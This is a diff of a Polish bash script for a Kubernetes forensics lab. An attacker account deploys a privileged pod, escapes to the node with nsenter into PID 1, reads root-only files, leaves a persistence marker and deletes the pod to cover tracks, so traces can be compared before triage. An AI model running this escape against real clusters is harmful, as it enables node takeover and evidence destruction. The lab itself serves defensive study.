@@ -3,30 +3,47 @@
 # Uruchamiane na HOŚCIE (stacja analityka) z działającym kubectl do klastra labu.
 #
 # Przebieg:
-#   deploy  — tworzy namespace i uprzywilejowanego poda (pod.yaml)
+#   setup   — (admin) namespace i konto atakującego z prawem do podów (attacker.yaml)
+#   deploy  — (atakujący) tworzy uprzywilejowanego poda (pod.yaml)
 #   escape  — z wnętrza poda wchodzi `nsenter` w przestrzenie nazw hosta (PID 1),
 #             czyta pliki dostępne tylko rootowi na węźle i zostawia marker persystencji
-#   clean   — usuwa poda i namespace (UWAGA: przed usunięciem zrób triage!)
-# Bez argumentu: deploy + escape.
+#   delete  — (atakujący) usuwa poda, żeby zatrzeć ślady; potem drugi triage
+#   clean   — (admin) usuwa namespace i marker z węzłów (UWAGA: dopiero po obu triage!)
+# Bez argumentu: setup + deploy + escape.
 #
 # Scenariusz uruchamiamy dwa razy: w fazie A (make phase-a) i w fazie B (make phase-b),
 # za każdym razem porównując, jakie ślady zostają. Zebranie dowodów: make triage.
-# shellcheck source=infra/lib.sh
-source "$(dirname "$0")/../../infra/lib.sh"
-need kubectl
-export KUBECONFIG=${KUBECONFIG:-$KUBECONFIG_PATH}
+# shellcheck source=scenarios/lib.sh
+source "$(dirname "$0")/../lib.sh"
 
 NS=${NS:-dev}
 POD=${POD:-privesc}
 DIR=$(cd "$(dirname "$0")" && pwd)
+SA=ci-deployer
 MARKER="/krycy-pwned-scenariusz1"
 
-deploy() {
-  log "scenariusz 1: tworzę namespace $NS i uprzywilejowanego poda $POD"
+# Marker z poprzedniego przebiegu udawałby dowód z bieżącego (np. z fazy A w fazie B)
+require_no_marker() {
+  local n state
+  for n in $(all_nodes); do
+    state=$(node_out "$n" sh -c "if [ -e $MARKER ]; then echo jest; else echo brak; fi")
+    [ "$state" = brak ] || die "na węźle $n jest marker z poprzedniego przebiegu; najpierw: $0 clean"
+  done
+}
+
+setup() {
+  require_no_marker
+  log "scenariusz 1: (admin) namespace $NS i konto atakującego $SA"
   kubectl create namespace "$NS" --dry-run=client -o yaml | kubectl apply -f -
-  kubectl apply -n "$NS" -f "$DIR/pod.yaml"
-  kubectl wait -n "$NS" --for=condition=Ready "pod/$POD" --timeout=120s
-  node=$(kubectl get pod -n "$NS" "$POD" -o jsonpath='{.spec.nodeName}')
+  kubectl apply -n "$NS" -f "$DIR/attacker.yaml"
+}
+
+deploy() {
+  attacker_login "$NS" "$SA"
+  log "scenariusz 1: (atakujący) tworzę uprzywilejowanego poda $POD"
+  as_attacker apply -n "$NS" -f "$DIR/pod.yaml"
+  as_attacker wait -n "$NS" --for=condition=Ready "pod/$POD" --timeout=120s
+  node=$(as_attacker get pod -n "$NS" "$POD" -o jsonpath='{.spec.nodeName}')
   log "pod $POD działa na węźle: $node"
 }
 
@@ -44,24 +61,34 @@ echo "--- persystencja: zostawiam marker '"$MARKER"' ---"; echo "krycy $(date -u
 '
 
 escape() {
+  attacker_login "$NS" "$SA"
   log "scenariusz 1: ucieczka z kontenera przez nsenter (proces 1 hosta)"
   # busybox ma applet nsenter; hostPID daje widoczność PID 1, privileged daje uprawnienia
-  kubectl exec -n "$NS" "$POD" -- \
+  as_attacker exec -n "$NS" "$POD" -- \
     nsenter --target 1 --mount --uts --ipc --net --pid -- sh -c "$host_cmds"
-  log "gotowe. Teraz: make triage NS=$NS POD=$POD, potem porównaj fazy A/B"
+  log "gotowe. Teraz: make triage NS=$NS POD=$POD, potem $0 delete i drugi triage"
+}
+
+delete_pod() {
+  attacker_login "$NS" "$SA"
+  log "scenariusz 1: (atakujący) usuwam poda $POD, zacieram ślady"
+  as_attacker delete pod -n "$NS" "$POD" --timeout=120s
+  after_delete "$NS" "$POD"
 }
 
 clean() {
-  warn "usuwam poda i namespace $NS — rób to DOPIERO po triage (dowody przepadną)"
-  kubectl delete -n "$NS" -f "$DIR/pod.yaml" --ignore-not-found --wait=false
+  local n
+  warn "usuwam namespace $NS i marker z węzłów — rób to DOPIERO po obu triage (dowody przepadną)"
   kubectl delete namespace "$NS" --ignore-not-found --wait=false
-  warn "marker $MARKER pozostaje na węźle (persystencja) — usuń go ręcznie po analizie"
+  for n in $(all_nodes); do node_exec "$n" rm -f "$MARKER" </dev/null; done
 }
 
 case ${1:-all} in
+  setup)  setup ;;
   deploy) deploy ;;
   escape) escape ;;
+  delete) delete_pod ;;
   clean)  clean ;;
-  all)    deploy; escape ;;
-  *) echo "Użycie: $0 [deploy|escape|clean]" >&2; exit 2 ;;
+  all)    setup; deploy; escape ;;
+  *) echo "Użycie: $0 [setup|deploy|escape|delete|clean]" >&2; exit 2 ;;
 esac
